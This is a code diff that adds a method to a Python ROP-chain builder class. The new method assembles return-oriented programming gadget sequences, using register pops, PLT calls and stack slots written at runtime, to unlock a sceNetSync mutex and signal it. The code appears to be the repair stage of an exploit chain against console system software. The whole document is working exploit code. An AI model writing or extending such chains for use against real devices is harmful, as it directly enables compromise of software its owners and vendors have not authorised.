@@ -378,6 +378,47 @@ class Rop:
             self.pop_rsi(1)                      # signal value = 1
             self.qw(N + sync_signal)
 
+    def repair_sync_compact(self, align_fn=None):
+        """Compact release of sceNetSync(3) mutex + signal (R11ck-3).
+
+        Used by the compact repair chains whose stack-alignment convention
+        differs from Rop.repair_net_state(); align_fn defaults to self.align.
+        """
+        if align_fn is None:
+            align_fn = self.align
+        N = self.N
+        LOAD = self.LC + LC_LOAD_RDI
+        if N_SYNC_OBJ_DIRECT is not None:
+            sync_addr = N + N_SYNC_OBJ_DIRECT
+            align_fn()
+            self.pop_rdi(sync_addr)
+            self.qw(N + N_PLT_MUTEX_UNLOCK)
+            align_fn()
+            self.pop_rdi(sync_addr)
+            self.pop_rsi(1)
+            self.qw(N + N_SYNC_SIGNAL)
+        elif N_SYNC_OBJ_PTR is not None:
+            self.pop_rdi(N + N_SYNC_OBJ_PTR)
+            self.qw(LOAD)                        # rax = sync_obj ptr
+            unlock_slot = self.pos() + 8
+            self.pop_rdi(0)
+            self.store()                         # write sync_obj into 2nd imm
+            align_fn()
+            self.set(unlock_slot, self.addr(self.pos() + 8))
+            self.pop_rdi(0)                      # rdi = sync_obj ptr
+            self.qw(N + N_PLT_MUTEX_UNLOCK)
+            align_fn()
+            self.pop_rdi(N + N_SYNC_OBJ_PTR)
+            self.qw(LOAD)                        # rax = sync_obj ptr
+            sig_slot = self.pos() + 8
+            self.pop_rdi(0)
+            self.store()                         # write sync_obj into 2nd imm
+            align_fn()
+            self.set(sig_slot, self.addr(self.pos() + 8))
+            self.pop_rdi(0)                      # rdi = sync_obj ptr
+            self.pop_rsi(1)                      # signal value = 1
+            self.qw(N + N_SYNC_SIGNAL)
+
     def call5_lk(self, name, a1, a2, a3, a4):
         """Call a 5-arg LK function.  5th arg (R8) is stale — OK for
         sysctlbyname writes (R8 ≥ 4) and aio_multi_wait mode 0 (unused)."""
